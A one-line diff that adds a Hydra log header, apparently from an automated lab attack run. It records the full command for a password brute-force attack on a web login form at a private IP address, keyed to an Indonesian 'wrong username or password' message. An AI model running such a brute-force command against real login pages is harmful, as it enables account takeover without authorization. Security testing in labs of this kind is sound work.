@@ -1,0 +1,1 @@
+# Hydra v9.8dev run at 2026-12-03 10:54:31 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.bRdWL05Vul -P /tmp/tmp.TCbWpYcW1J -s 8080 -f -o runs/attack/sa-twin-1-20261203T035419Z/hydra-20261203T035425Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
